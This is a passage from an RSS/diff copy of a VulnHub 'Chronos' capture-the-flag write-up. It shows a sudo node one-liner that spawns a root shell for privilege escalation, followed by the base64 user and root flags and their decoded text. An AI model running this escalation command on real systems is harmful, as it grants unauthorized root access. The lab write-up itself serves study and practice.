+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo /usr/local/bin/node -e <span style="color:#e6db74">&#39;require(&#34;child_process&#34;).spawn(&#34;/bin/sh&#34;,{stdio:[0,1,2]})&#39;</span>
+</span></span></code></pre></div><p><img alt="Sudo Permissions" loading="lazy" src="/images/vulnhub/chronos/sudo_perm_imera.png"></p>
+<p>Executing the command immediately spawned a root shell, completing the privilege escalation.</p>
+<hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user.txt
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>byBjaHJvbm9zIHBlcm5hZWkgZmlsZSBtb3UK
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Decoded:
+</span></span><span style="display:flex;"><span>o chronos pernaei file mou
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>root.txt
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>YXBvcHNlIHNpb3BpIG1hemV1b3VtZSBvbmVpcmEK
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Decoded:
+</span></span><span style="display:flex;"><span>apopse siopi mazeuoume oneira
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
   </channel>
 </rss>
